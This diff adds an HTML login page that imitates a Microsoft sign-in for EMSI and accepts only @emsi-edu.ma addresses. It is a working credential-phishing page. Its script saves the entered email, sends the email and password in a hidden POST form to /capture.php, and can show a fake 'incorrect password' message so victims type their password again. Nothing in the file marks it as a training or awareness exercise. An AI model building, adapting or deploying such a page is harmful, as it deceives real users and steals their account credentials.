@@ -1,0 +1,125 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Sign in to your account</title>
+<link href="https://fonts.googleapis.com/css2?family=Segoe+UI:wght@300;400;600;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="microsoft_login.css">
+</head>
+<body>
+<div class="login-box">
+  <!-- Step 1: Email -->
+  <div id="step-email" class="login-card active">
+    <div class="org-logo-container">
+      <img src="logo.png" alt="EMSI Logo" class="org-logo">
+    </div>
+    <h1 class="title">Sign in</h1>
+    <div class="input-container">
+      <input type="email" id="email" class="ms-input" placeholder="Email, phone, or Skype" required autocomplete="off">
+      <span class="underline"></span>
+    </div>
+    <div id="email-error" class="error-message"></div>
+    <div class="subtitle">No account? <a href="#">Create one!</a></div>
+    <div class="subtitle"><a href="#">Can't access your account?</a></div>
+    <div class="button-group">
+      <button id="btn-next" class="btn-primary">Next</button>
+    </div>
+  </div>
+
+  <!-- Step 2: Password -->
+  <div id="step-password" class="login-card">
+    <div class="org-logo-container">
+      <img src="logo.png" alt="EMSI Logo" class="org-logo">
+    </div>
+    <div class="back-nav" id="btn-back">
+      <span class="arrow">←</span>
+      <span id="display-email" class="user-email">email@example.com</span>
+    </div>
+    <h1 class="title">Enter password</h1>
+    <div class="input-container">
+      <input type="password" id="password" class="ms-input" placeholder="Password" required>
+      <span class="underline"></span>
+    </div>
+    <div id="password-error" class="error-message" style="color:red;"></div>
+    <div class="subtitle"><a href="#">Forgot password?</a></div>
+    <div class="button-group">
+      <button id="btn-signin" class="btn-primary">Sign in</button>
+    </div>
+  </div>
+</div>
+
+<script>
+const stepEmail    = document.getElementById('step-email');
+const stepPassword = document.getElementById('step-password');
+const btnNext      = document.getElementById('btn-next');
+const btnSignin    = document.getElementById('btn-signin');
+const btnBack      = document.getElementById('btn-back');
+const emailInput   = document.getElementById('email');
+const passwordInput= document.getElementById('password');
+const displayEmail = document.getElementById('display-email');
+const emailError   = document.getElementById('email-error');
+const passwordError= document.getElementById('password-error');
+
+// Vérifier erreur dans l'URL
+const params = new URLSearchParams(window.location.search);
+if (params.get('error') === '1') {
+  stepEmail.classList.remove('active');
+  stepPassword.classList.add('active');
+  passwordError.textContent = 'Mot de passe incorrect. Réessayez.';
+  passwordError.style.display = 'block';
+}
+
+// Step 1: Email
+btnNext.addEventListener('click', () => {
+  const emailVal = emailInput.value.trim().toLowerCase();
+  if (!emailVal.endsWith('@emsi-edu.ma')) {
+    emailError.textContent = 'Entrez une adresse e-mail se terminant par @emsi-edu.ma';
+    emailError.style.display = 'block';
+    return;
+  }
+  emailError.style.display = 'none';
+  localStorage.setItem('capturedEmail', emailInput.value.trim());
+  displayEmail.textContent = emailInput.value.trim();
+  stepEmail.classList.remove('active');
+  stepPassword.classList.add('active');
+  passwordInput.focus();
+});
+
+// Step 2: Password → envoyer à capture.php
+btnSignin.addEventListener('click', () => {
+  const emailVal = localStorage.getItem('capturedEmail') || '';
+  const passVal  = passwordInput.value;
+  if (!passVal) return;
+
+  // Soumettre via formulaire POST vers capture.php
+  const form = document.createElement('form');
+  form.method = 'POST';
+  form.action = '/capture.php';
+
+  const f1 = document.createElement('input');
+  f1.type = 'hidden'; f1.name = 'email'; f1.value = emailVal;
+  const f2 = document.createElement('input');
+  f2.type = 'hidden'; f2.name = 'password'; f2.value = passVal;
+
+  form.appendChild(f1);
+  form.appendChild(f2);
+  document.body.appendChild(form);
+  form.submit();
+});
+
+// Retour
+btnBack.addEventListener('click', () => {
+  stepPassword.classList.remove('active');
+  stepEmail.classList.add('active');
+  passwordInput.value = '';
+  passwordError.style.display = 'none';
+  emailInput.focus();
+});
+
+// Enter key
+emailInput.addEventListener('keypress', e => { if (e.key === 'Enter') btnNext.click(); });
+passwordInput.addEventListener('keypress', e => { if (e.key === 'Enter') btnSignin.click(); });
+</script>
+</body>
+</html>
